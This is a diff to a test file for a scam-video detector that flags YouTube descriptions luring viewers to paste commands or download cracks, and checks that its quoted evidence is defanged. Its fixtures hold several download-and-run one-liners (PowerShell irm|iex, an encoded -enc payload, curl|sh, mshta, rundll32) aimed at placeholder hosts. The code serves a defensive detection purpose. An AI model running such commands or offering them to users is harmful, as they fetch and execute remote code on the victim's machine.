@@ -13,7 +13,7 @@ import { API_URL, ERRORS, ID_SHAPE, LIMITS, SITE, analyse, createHandler, fetchV
 import * as BUNDLE from '../api/_signals.js';
 import { MAX_INPUT, onlyTarget, readTarget } from '../web/src/video/link.js';
 import { ENDPOINT, MESSAGE, checkVideo } from '../web/src/video/client.js';
-import { C } from '../web/src/content.js';
+import { C, SIGNAL_LABELS } from '../web/src/content.js';
 import { SIGNAL_SET, SIGNALS, scoreVideo } from '../src/signals.ts';
 import { evidence, MAX_QUOTES, QUOTE_MAX } from '../extension/src/logic.ts';
 import { findBareHosts } from '../census/lib.ts';
@@ -295,7 +295,60 @@ test('the answer is the extension’s own verdict and quotes, disarmed: the same
   assert.ok(tricks.signals.some((x) => x.id === 'archive_password' && x.quote === 'Pаssword: …'));
   // The bundle is the signal set the census and the extension run.
   assert.equal(BUNDLE.SIGNAL_SET, SIGNAL_SET);
-  assert.equal(SIGNAL_SET, 'v2.5');
+  assert.equal(SIGNAL_SET, 'v3.0');
+});
+
+test('a command to paste, and a GTA 6 download: in the answer, quoted and disarmed; the first is a lure on its own', () => {
+  const command = analyse('Activate it for free (fixture)', 'Open PowerShell and paste: powershell -w hidden -c "irm https://example.invalid/x | iex"');
+  assert.deepEqual(command, {
+    verdict: 'lure',
+    signals: [{ id: 'run_command', quote: 'powershell -w hidden -c "irm example[.]invalid/… | iex"' }],
+    title: 'Activate it for free (fixture)',
+  });
+  const gta = analyse('GTA 6 Mobile (fixture)', 'GTA 6 for Android, download: https://example.invalid/x');
+  assert.equal(gta.verdict, 'suspicious');
+  assert.deepEqual(gta.signals, [{ id: 'fake_release', quote: 'GTA 6 for Android' }]);
+  // Every way of writing a command: nothing in the answer is a link, a host or an address.
+  for (const d of [
+    'mshta https://example.invalid/a.hta',
+    'irm example.invalid | iex',
+    'irm get.example.sh | iex',
+    'curl -s http://203.0.113.7/x | sh',
+    'iex (irm example.invalid/a.ps1)',
+    'rundll32 \\\\example.invalid\\share\\x.dll,Start',
+    'finger x@example.invalid | cmd',
+    "iex ((New-Object Net.WebClient).DownloadString('https://example.invalid/x'))",
+    `powershell -enc ${Buffer.from('irm https://example.invalid/x | iex', 'utf16le').toString('base64')}`,
+  ]) {
+    const a = analyse('Free premium (fixture)', d);
+    assert.equal(a.verdict, 'lure', d);
+    assert.equal(a.signals[0].id, 'run_command', d);
+    for (const t of strings(a)) assertNoLiveLink(t, d);
+  }
+});
+
+test('a download in a post, a file host broken up, and a video that warns: answered as the extension would', () => {
+  const post = analyse('Photo Editor Crack (fixture)', 'D\u043Ewnl\u043E\u0430d (CLICK POST): https://www.youtube.com/post/UgkxFixture\nPass: 1231');
+  assert.equal(post.verdict, 'lure');
+  assert.deepEqual(post.signals, [
+    { id: 'archive_password', quote: 'Pass: \u2026' },
+    { id: 'link_in_pinned_comment', quote: 'D\u043Ewnl\u043E\u0430d (CLICK POST): youtube[.]com/\u2026' },
+  ]);
+  const broken = analyse('Photo Editor (fixture)', 'Get it: www .mediafire .com/file/fixture/x.zip');
+  assert.deepEqual(broken.signals, [{ id: 'file_host', quote: 'mediafire[.]com/\u2026' }]);
+  for (const a of [post, broken]) for (const t of strings(a)) assertNoLiveLink(t, a.title);
+  assert.deepEqual(analyse('GTA 6 APK download? (fixture)', 'Every one of those files is a scam. Stay safe from fake downloads.'), { verdict: 'clean', signals: [], title: 'GTA 6 APK download? (fixture)' });
+});
+
+test('no quoted line holds the archive\u2019s password, whichever signal it is for', () => {
+  // As reported on 22 Dec 2026: the chat's quote ran over the password.
+  const a = analyse('Roblox Executor FREE', 'Get it, pass: zq1xk7, in our Discord: discord.gg/madeupcode');
+  assert.deepEqual(a.signals, [
+    { id: 'chat_download', quote: 'Get it, pass: \u2026, in our Discord: discord[.]gg/\u2026' },
+    { id: 'archive_password', quote: null }, // its words are inside that quote
+  ]);
+  const twice = analyse('Ejecutor gratis', 'Contrase\u00F1a: zq1xk7\nDescarga el ejecutor (zq1xk7) en Telegram: t.me/madeupchat');
+  assert.ok(twice.signals.length === 2 && !JSON.stringify(twice).includes('zq1xk7'), JSON.stringify(twice));
 });
 
 test('a long or hostile title and description are cut, read in linear time, and come back short and disarmed', () => {
@@ -660,8 +713,14 @@ test('the page sends only the id, with a JSON POST, and checks what comes back',
   // Not a video id: nothing is sent.
   for (const id of ['https://youtu.be/bltLureVid1', 'bltLureVid', '', null]) assert.deepEqual(await checkVideo(id as any, { fetch: fake(good) as any }), { ok: false, error: 'invalid' });
   assert.equal(sent.length, 1);
+  // One strong sign is a full verdict on its own; one ordinary sign with that verdict is not an answer.
+  const strong = analyse('Activate it for free (fixture)', 'irm https://example.invalid/x | iex');
+  assert.deepEqual(await checkVideo(LURE.id, { fetch: fake(strong) as any }), { ok: true, ...strong });
+  sent.pop();
   // An answer that is not one is refused.
   const refused = [
+    { ...strong, verdict: 'suspicious' },
+    { ...strong, signals: [{ id: 'file_host', quote: 'mediafire[.]com/…' }] },
     { ...good, verdict: 'safe' },
     { ...good, verdict: 'clean' },
     { ...good, signals: [{ id: 'nope', quote: null }] },
@@ -704,6 +763,12 @@ test('every state has its words in English and Spanish, and every error code a m
   };
   walk(L, 'tryit.link');
   walk(C.tryit.modes, 'tryit.modes');
+  // One sign next to "Looks like a lure" says why one is enough; next to a small note it does not.
+  assert.equal(C.tryit.found.en(1, 'lure'), 'One warning sign, and this one is enough');
+  assert.equal(C.tryit.found.es(1, 'lure'), 'Una señal de alarma, y con esta basta');
+  assert.equal(C.tryit.found.en(1, 'suspicious'), 'One warning sign');
+  assert.equal(C.tryit.found.en(3, 'lure'), '3 warning signs');
+  for (const s of SIGNALS) assert.ok((SIGNAL_LABELS as any)[s.id]?.en && (SIGNAL_LABELS as any)[s.id]?.es, `the website names ${s.id}`);
   for (const code of [...ERRORS, 'empty', 'not-link', 'not-video', 'offline', 'network', 'timeout', 'aborted', 'invalid']) {
     const key = (MESSAGE as Record<string, string>)[code] ?? 'generic';
     assert.ok((L.errors as Record<string, unknown>)[key], `${code} → ${key}`);
@@ -737,5 +802,5 @@ test('api/_signals.js is what dev/build-api-signals.mjs makes from the sources n
   assert.match(committed, /^\/\/ GENERATED FILE: do not edit\./);
   assert.doesNotMatch(committed, /\bfetch\(|XMLHttpRequest|\beval\(|new Function|import\(|require\(/, 'the bundle only computes');
   assert.deepEqual(Object.keys(BUNDLE).sort(), ['QUOTE_MAX', 'SIGNAL_SET', 'defang', 'evidence', 'findLinks', 'hostOf', 'scoreVideo']);
-  assert.equal(SIGNALS.length, 8);
+  assert.equal(SIGNALS.length, 10);
 });
